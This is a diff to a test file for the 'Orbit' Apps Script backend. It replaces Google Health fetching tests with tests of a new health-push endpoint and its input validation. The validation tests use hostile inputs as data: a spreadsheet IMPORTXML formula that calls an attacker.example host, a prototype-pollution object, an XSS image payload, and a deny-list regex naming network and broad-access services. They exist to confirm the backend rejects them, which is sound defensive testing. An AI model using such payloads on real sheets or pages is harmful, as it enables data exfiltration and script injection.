@@ -1,8 +1,8 @@
-// Runs the real Apps Script sources against in-memory fakes:  npm test  (in v1/backend)
+// Runs the real Orbit backend sources (src/) against in-memory fakes:  npm test  (in v1/backend)
+// The Orbit Health script (health/) has its own file, health.test.mjs.
 import assert from 'node:assert/strict'
-import { readFileSync } from 'node:fs'
+import { readdirSync, readFileSync } from 'node:fs'
 import { beforeEach, describe, test } from 'node:test'
-import { addPoints, dailyPoint, HEALTH_HOST, sleepPoint, weightPoint } from '../tools/fake-health.mjs'
 import { loadBackend, post } from '../tools/fakes.mjs'
 
 let w // fake world
@@ -23,27 +23,7 @@ const sync = (body) => post(w.ctx, { key, op: 'sync', ...body })
 const addDays = (s, n) => new Date(Date.UTC(+s.slice(0, 4), +s.slice(5, 7) - 1, +s.slice(8, 10) + n)).toISOString().slice(0, 10)
 const today = new Date().toISOString().slice(0, 10) // the fake script time zone formats in UTC
 const day = (n) => addDays(today, n)
-const healthRow = (date) => rows('Health').find((r) => r[0] === date)
-const hcol = (date, h) => healthRow(date)?.[header('Health').indexOf(h)]
-
-/** Three nights (woke up 3, 2 and 1 days ago) with daily values, steps and a weight. */
-function seedNights() {
-  const h = w.health
-  addPoints(h, 'sleep',
-    sleepPoint({ start: `${day(-4)}T23:00` }),
-    sleepPoint({ start: `${day(-3)}T22:30`, deep: 60, rem: 70, light: 200, awake: 30 }),
-    sleepPoint({ start: `${day(-2)}T23:40`, deep: 90, rem: 100, light: 230, awake: 20 }),
-  )
-  for (const [n, rhr, hrv] of [[-3, '55', 41.27], [-2, '57', 36.5], [-1, '53', 48.04]]) {
-    addPoints(h, 'daily-resting-heart-rate', dailyPoint('daily-resting-heart-rate', day(n), { beatsPerMinute: rhr }))
-    addPoints(h, 'daily-heart-rate-variability', dailyPoint('daily-heart-rate-variability', day(n), { averageHeartRateVariabilityMilliseconds: hrv }))
-    h.steps[day(n)] = 8000 + n
-  }
-  addPoints(h, 'daily-oxygen-saturation', dailyPoint('daily-oxygen-saturation', day(-1), { averagePercentage: 96.44 }))
-  addPoints(h, 'daily-respiratory-rate', dailyPoint('daily-respiratory-rate', day(-1), { breathsPerMinute: 14.26 }))
-  addPoints(h, 'daily-sleep-temperature-derivations', dailyPoint('daily-sleep-temperature-derivations', day(-1), { nightlyTemperatureCelsius: 34.1, baselineTemperatureCelsius: 33.85 }))
-  addPoints(h, 'weight', weightPoint(`${day(-1)}T07:10`, 72.36), weightPoint(`${day(-1)}T21:00`, 72.9))
-}
+const hcol = (date, h) => rows('Health').find((r) => r[0] === date)?.[header('Health').indexOf(h)]
 
 beforeEach(() => {
   w = loadBackend()
@@ -72,48 +52,23 @@ describe('setup', () => {
 })
 
 describe('security', () => {
-  test('the manifest asks only for per-file Drive access, triggers, outbound calls and read-only health data', () => {
+  test('the manifest asks only for per-file Drive access and triggers', () => {
     const m = JSON.parse(readFileSync(new URL('../src/appsscript.json', import.meta.url)))
-    assert.deepEqual(m.oauthScopes, [
-      'https://www.googleapis.com/auth/drive.file',
-      'https://www.googleapis.com/auth/script.scriptapp',
-      'https://www.googleapis.com/auth/script.external_request',
-      'https://www.googleapis.com/auth/googlehealth.sleep.readonly',
-      'https://www.googleapis.com/auth/googlehealth.health_metrics_and_measurements.readonly',
-      'https://www.googleapis.com/auth/googlehealth.activity_and_fitness.readonly',
-    ])
-    assert.ok(m.oauthScopes.filter((s) => s.includes('googlehealth')).every((s) => s.endsWith('.readonly')))
+    assert.deepEqual(m.oauthScopes, ['https://www.googleapis.com/auth/drive.file', 'https://www.googleapis.com/auth/script.scriptapp'])
     assert.equal(m.webapp.executeAs, 'USER_DEPLOYING')
   })
 
-  test('the sources use no broad service, and talk to nothing but the Google Health API', () => {
+  test('the sources use no broad service and make no network call', () => {
     const SRC = new URL('../src/', import.meta.url)
-    const files = ['Health.js', 'Main.js', 'Setup.js', 'Store.js', 'Tables.js']
-    let fetchCalls = 0
+    const files = readdirSync(SRC).filter((f) => f.endsWith('.js'))
+    assert.ok(files.length >= 5)
     for (const f of files) {
       const src = readFileSync(new URL(f, SRC), 'utf8')
         .replace(/\/\*[\s\S]*?\*\//g, '')
         .replace(/^\s*\/\/.*$/gm, '')
-      assert.doesNotMatch(src, /\b(SpreadsheetApp|DriveApp|GmailApp|MailApp|CalendarApp|DocumentApp|eval|Function\()\b/, f)
-      if (f !== 'Health.js') assert.doesNotMatch(src, /\bUrlFetchApp\b/, f)
-      fetchCalls += (src.match(/UrlFetchApp\.fetch\(/g) ?? []).length
-      for (const url of src.match(/https?:\/\/[^'"\s]*/g) ?? []) assert.ok(url.startsWith(HEALTH_HOST), `${f}: ${url}`)
+      assert.doesNotMatch(src, /\b(SpreadsheetApp|DriveApp|GmailApp|MailApp|CalendarApp|DocumentApp|UrlFetchApp|eval|Function\()\b/, f)
+      assert.doesNotMatch(src, /https?:\/\//, `${f} contains a URL`)
     }
-    assert.equal(fetchCalls, 1, 'one single call site, in healthFetch_')
-  })
-
-  test('health requests go only to the Health API, with the script token and without following redirects', () => {
-    seedNights()
-    w.ctx.setupHealth()
-    assert.ok(w.calls.fetches.length > 5)
-    for (const c of w.calls.fetches) {
-      assert.ok(c.url.startsWith(HEALTH_HOST), c.url)
-      assert.equal(c.headers.Authorization, 'Bearer fake-oauth-token')
-      assert.equal(c.followRedirects, false)
-      assert.equal(c.muteHttpExceptions, true)
-    }
-    assert.throws(() => w.ctx.healthFetch_('../../oauth2/v1/tokeninfo'), /health-bad-path/)
-    assert.throws(() => w.ctx.healthFetch_('dataTypes/sleep/dataPoints?x=1'), /health-bad-path/)
   })
 
   test('rejects a missing or wrong key with the same answer', () => {
@@ -303,154 +258,107 @@ describe('sync', () => {
   })
 })
 
-describe('health', () => {
-  test('setupHealth imports the recent nights with daily values and schedules the 2-hourly check', () => {
-    seedNights()
-    const r = w.ctx.setupHealth()
-    assert.equal(r.error, null)
-    assert.equal(r.written, 3)
-    assert.equal(r.latest, day(-1))
-    assert.deepEqual(rows('Health').map((x) => x[0]).sort(), [day(-3), day(-2), day(-1)])
-    assert.equal(hcol(day(-3), 'Sleep (h)'), 6.92) // 80 + 95 + 240 min asleep
-    assert.equal(hcol(day(-3), 'Deep (min)'), 80)
-    assert.equal(hcol(day(-3), 'Efficiency (%)'), 92)
-    assert.equal(hcol(day(-3), 'Resting HR'), 55)
-    assert.equal(hcol(day(-3), 'HRV'), 41.3)
-    assert.equal(hcol(day(-1), 'Steps'), 7999)
-    assert.equal(hcol(day(-1), 'SpO2'), 96.4)
-    assert.equal(hcol(day(-1), 'Breathing (/min)'), 14.3)
-    assert.equal(hcol(day(-1), 'Skin temp Δ (°C)'), 0.25)
-    assert.equal(hcol(day(-1), 'Weight (kg)'), 72.9, 'the newest weighing of the day')
-    assert.equal(hcol(day(-1), 'Source'), 'google-health')
-    assert.equal(hcol(day(-2), 'SpO2'), '')
-    const trig = w.triggers.find((t) => t.getHandlerFunction() === 'healthPull')
-    assert.equal(trig.every, '2h')
-    assert.match(w.logs.join('\n'), /Google Health is connected/)
-    // devices get the rows through the normal sync
-    const got = sync({ since: 0 }).changes.health
-    assert.equal(got.length, 3)
-    assert.equal(got.find((x) => x.date === day(-1)).hrv, 48)
-    assert.equal(typeof got[0].sleepStart, 'number')
-  })
+describe('health intake (Orbit Health → backend)', () => {
+  const push = (body, k = w.props.get('ORBIT_HEALTH_KEY')) => post(w.ctx, { key: k, op: 'healthPush', ...body })
+  const night = (extra = {}) => ({ sleepMin: 420, deepMin: 80, sleepStart: Date.parse(`${day(-2)}T22:00:00Z`), sleepEnd: Date.parse(`${day(-1)}T05:30:00Z`), restingHr: 54, ...extra })
+  const ALL = ['sleep', 'restingHr', 'hrv', 'spo2', 'breathRate', 'skinTemp', 'steps', 'weight']
 
-  test('one main sleep per wake-up day; duplicates are ignored and naps counted once', () => {
-    addPoints(w.health, 'sleep',
-      sleepPoint({ start: `${day(-2)}T23:00` }),
-      // the same night reported by a second source, not marked as main
-      sleepPoint({ start: `${day(-2)}T23:05`, deep: 10, rem: 10, light: 300, awake: 60, main: false }),
-      sleepPoint({ start: `${day(-1)}T14:00`, deep: 0, rem: 0, light: 25, awake: 5, nap: true }),
-      sleepPoint({ start: `${day(-1)}T14:02`, deep: 0, rem: 0, light: 20, awake: 5, nap: true }),
-      // classic (no stages) night
-      sleepPoint({ start: `${day(-3)}T01:00`, classic: true, awake: 40 }),
-    )
-    w.ctx.setupHealth()
-    assert.equal(hcol(day(-1), 'Sleep (h)'), 6.92)
-    assert.equal(hcol(day(-1), 'Naps (min)'), 25)
-    assert.equal(hcol(day(-3), 'Sleep (h)'), 6.92)
-    assert.equal(hcol(day(-3), 'Deep (min)'), '')
-    assert.equal(hcol(day(-3), 'Awake (min)'), 40)
-  })
+  test('showHealthKey makes one 64-hex key; each key works only for its own ops', () => {
+    assert.equal(push({ error: null }, 'x'.repeat(64)).error, 'unauthorized', 'no health key yet')
+    assert.equal(push({ error: null }, key).error, 'unauthorized', 'the app key cannot push health data')
+    w.ctx.showHealthKey()
+    const hk = w.props.get('ORBIT_HEALTH_KEY')
+    assert.match(hk, /^[0-9a-f]{64}$/)
+    assert.notEqual(hk, key)
+    w.ctx.showHealthKey()
+    assert.equal(w.props.get('ORBIT_HEALTH_KEY'), hk, 'running it again keeps the key')
 
-  test('an unchanged re-check writes nothing; a re-processed night updates one row', () => {
-    seedNights()
-    w.ctx.setupHealth()
-    const rev = Number(w.props.get('ORBIT_REV'))
-    const writes = w.calls.valueWrites.length
-    w.ctx.healthPull()
-    assert.equal(Number(w.props.get('ORBIT_REV')), rev)
-    assert.equal(w.calls.valueWrites.length, writes)
+    assert.equal(push({ error: null }).ok, true)
+    assert.equal(push({ error: null }, key).error, 'unauthorized')
+    for (const op of ['ping', 'sync', 'health', 'nope']) assert.equal(post(w.ctx, { key: hk, op }).error, 'unauthorized', op)
+    assert.equal(post(w.ctx, { key: hk, op: 'sync', push: { health: [{ date: day(-1), sleepMin: 1, updatedAt: 9e12 }] } }).error, 'unauthorized')
 
-    // the watch synced late: the last night gets its final stages
-    const last = w.health.points.sleep.at(-1).sleep.summary
-    last.stagesSummary[0].minutes = '101'
-    w.ctx.healthPull()
-    assert.equal(Number(w.props.get('ORBIT_REV')), rev + 1)
-    assert.equal(hcol(day(-1), 'Deep (min)'), 101)
-    assert.deepEqual(sync({ since: rev }).changes.health.map((x) => x.date), [day(-1)])
-  })
-
-  test('a failing data type keeps its stored values; temporary errors are retried', () => {
-    seedNights()
-    w.health.flaky['daily-resting-heart-rate'] = 2
-    w.ctx.setupHealth()
-    assert.equal(hcol(day(-1), 'Resting HR'), 53, 'two 503 answers, then success')
-
-    w.health.fail['daily-oxygen-saturation'] = 500
-    w.health.steps[day(-1)] = 12000
-    w.ctx.healthPull()
-    assert.equal(hcol(day(-1), 'SpO2'), 96.4, 'kept from the last good pull')
-    assert.equal(hcol(day(-1), 'Steps'), 12000)
-    assert.equal(w.ctx.healthStatus_().error, 'health-partial')
-  })
-
-  test('an account not linked to Google Health stops setup with a clear message', () => {
-    w.health.linked = false
-    assert.throws(() => w.ctx.setupHealth(), /health-not-linked/)
-    assert.match(w.logs.join('\n'), /Google Health app/)
+    w.ctx.resetHealthKey()
+    assert.equal(push({ error: null }, hk).error, 'unauthorized', 'reset invalidates the old key')
+    w.ctx.removeHealthKey()
+    assert.equal(push({ error: null }, hk).error, 'unauthorized')
     assert.equal(w.ctx.healthStatus_().enabled, false)
-    assert.equal(w.triggers.some((t) => t.getHandlerFunction() === 'healthPull'), false)
   })
 
-  test('a lost permission is reported as a code, without the API message and without writing', () => {
-    seedNights()
-    w.ctx.setupHealth()
+  test('stores the window: range-checked numbers only, unknown fields and stray dates dropped', () => {
+    w.ctx.showHealthKey()
+    const r = push({
+      error: null,
+      from: day(-3),
+      to: day(1),
+      ok: [...ALL, 'evil', 7],
+      days: {
+        [day(-1)]: night({ restingHr: 900, hrv: '45', spo2: 97.2, note: '=IMPORTXML("https://attacker.example","//x")', __proto__: { polluted: 1 } }),
+        [day(-2)]: { steps: 12000, weightKg: -5, sleepEnd: 1e20 },
+        [day(-9)]: night(),
+        [day(3)]: night(),
+        '2026-1-1': night(),
+      },
+    })
+    assert.deepEqual(r, { ok: true, written: 2, latest: day(-1) })
+    assert.deepEqual(rows('Health').map((x) => x[0]).sort(), [day(-2), day(-1)])
+    assert.equal(hcol(day(-1), 'Sleep (h)'), 7)
+    assert.equal(hcol(day(-1), 'Resting HR'), '', 'out of range')
+    assert.equal(hcol(day(-1), 'HRV'), '', 'not a number')
+    assert.equal(hcol(day(-1), 'SpO2'), 97.2)
+    assert.equal(hcol(day(-2), 'Steps'), 12000)
+    assert.equal(hcol(day(-2), 'Weight (kg)'), '')
+    const stored = JSON.parse(hcol(day(-1), 'data'))
+    assert.deepEqual(Object.keys(stored).sort(), ['date', 'deepMin', 'deleted', 'sleepEnd', 'sleepMin', 'sleepStart', 'source', 'spo2', 'updatedAt'])
+    assert.equal(({}).polluted, undefined)
+    assert.equal(sync({ since: 0 }).changes.health.length, 2, 'devices get the rows through the normal sync')
+  })
+
+  test('malformed windows are refused as a whole', () => {
+    w.ctx.showHealthKey()
+    const bad = [
+      { from: day(-200), to: day(1), days: {} },
+      { from: day(1), to: day(5), days: {} },
+      { from: day(-1), to: day(-1), days: {} },
+      { from: day(-1), to: 'tomorrow', days: {} },
+      { from: day(-1), to: day(1), days: [night()] },
+      { from: day(-1), to: day(1), days: 'x' },
+      { from: day(-1), to: day(1), days: Object.fromEntries(Array.from({ length: 131 }, (_, i) => [`x${i}`, {}])) },
+    ]
+    for (const b of bad) assert.equal(push({ error: null, ...b }).error, 'bad-request', JSON.stringify(b).slice(0, 60))
+    assert.equal(rows('Health').length, 0)
+  })
+
+  test('a group that was not read keeps its values; a date with nothing left is deleted', () => {
+    w.ctx.showHealthKey()
+    push({ from: day(-2), to: day(0), ok: ALL, days: { [day(-1)]: night({ steps: 8000 }) } })
+    push({ error: 'health-partial', from: day(-2), to: day(0), ok: ['sleep', 'steps'], days: { [day(-1)]: { sleepMin: 430, steps: 9000 } } })
+    assert.equal(hcol(day(-1), 'Resting HR'), 54, 'restingHr was not read this time')
+    assert.equal(hcol(day(-1), 'Steps'), 9000)
+    assert.equal(hcol(day(-1), 'Deep (min)'), '', 'sleep was read: a missing value means gone')
     const rev = w.props.get('ORBIT_REV')
-    w.health.fail.sleep = 403
-    w.ctx.healthPull()
-    const st = w.ctx.healthStatus_()
-    assert.equal(st.error, 'health-auth')
-    assert.equal(w.props.get('ORBIT_REV'), rev)
-    const everything = w.logs.join('\n') + JSON.stringify(st) + JSON.stringify(post(w.ctx, { key, op: 'health' }))
-    assert.doesNotMatch(everything, /secret detail/)
-    assert.doesNotMatch(everything, /fake-oauth-token/)
-  })
-
-  test('a night deleted in Google Health is removed from Orbit', () => {
-    seedNights()
-    w.ctx.setupHealth()
-    w.health.points.sleep.pop()
-    w.health.points['daily-resting-heart-rate'] = w.health.points['daily-resting-heart-rate'].filter((p) => p.dailyRestingHeartRate.date.day !== Number(day(-1).slice(8)))
-    w.health.points['daily-heart-rate-variability'] = []
-    w.health.points['daily-oxygen-saturation'] = []
-    w.health.points['daily-respiratory-rate'] = []
-    w.health.points['daily-sleep-temperature-derivations'] = []
-    w.health.points.weight = []
-    delete w.health.steps[day(-1)]
-    w.ctx.healthPull()
+    push({ from: day(-2), to: day(0), ok: ['sleep', 'steps'], days: { [day(-1)]: { sleepMin: 430, steps: 9000 } } })
+    assert.equal(w.props.get('ORBIT_REV'), rev, 'unchanged values write nothing')
+    push({ from: day(-2), to: day(0), ok: ALL, days: {} })
     assert.equal(hcol(day(-1), 'deleted'), 1)
-    assert.equal(hcol(day(-2), 'deleted'), 0)
   })
 
-  test("op 'health' needs the key, exposes only status fields and limits manual fetches", () => {
-    assert.equal(post(w.ctx, { op: 'health', run: true }).error, 'unauthorized')
-    let r = post(w.ctx, { key, op: 'health', run: true })
-    assert.deepEqual(r.health, { enabled: false, lastRun: null, lastOk: null, error: null, latest: null })
-    assert.equal(w.calls.fetches.length, 0, 'nothing is fetched before setupHealth()')
-
-    seedNights()
-    w.ctx.setupHealth()
-    const n = w.calls.fetches.length
-    r = post(w.ctx, { key, op: 'health', run: true })
-    assert.equal(w.calls.fetches.length, n, 'a fetch right after the last one is skipped')
-    assert.deepEqual(Object.keys(r.health).sort(), ['enabled', 'error', 'lastOk', 'lastRun', 'latest'])
-
-    const st = JSON.parse(w.props.get('ORBIT_HEALTH_STATUS'))
-    w.props.set('ORBIT_HEALTH_STATUS', JSON.stringify({ ...st, lastRun: Date.now() - 6 * 60 * 1000 }))
-    post(w.ctx, { key, op: 'health', run: true })
-    assert.ok(w.calls.fetches.length > n)
-    assert.equal(post(w.ctx, { key, op: 'ping' }).health.latest, day(-1))
-    assert.equal(sync({ since: 0 }).health.enabled, true)
-  })
-
-  test('disableHealth stops the automatic import and keeps the rows', () => {
-    seedNights()
-    w.ctx.setupHealth()
-    w.ctx.disableHealth()
-    assert.equal(w.triggers.some((t) => t.getHandlerFunction() === 'healthPull'), false)
-    const n = w.calls.fetches.length
-    w.ctx.healthPull()
-    assert.equal(w.calls.fetches.length, n)
-    assert.equal(rows('Health').length, 3)
+  test('the status keeps times and short codes only; off switches it off', () => {
+    w.ctx.showHealthKey()
+    assert.deepEqual({ ...w.ctx.healthStatus_() }, { enabled: false, lastRun: null, lastOk: null, error: null, latest: null })
+    push({ error: 'health-auth' })
+    let st = post(w.ctx, { key, op: 'ping' }).health
+    assert.equal(st.enabled, true)
+    assert.equal(st.error, 'health-auth')
+    assert.equal(st.lastOk, null)
+    assert.equal(typeof st.lastRun, 'number')
+    push({ error: '<img src=x onerror=alert(1)>' })
+    st = sync({ since: 0 }).health
+    assert.equal(st.error, null)
+    assert.equal(typeof st.lastOk, 'number')
+    assert.deepEqual(Object.keys(st).sort(), ['enabled', 'error', 'lastOk', 'lastRun', 'latest'])
+    push({ off: true })
+    assert.equal(w.ctx.healthStatus_().enabled, false)
   })
 })
 
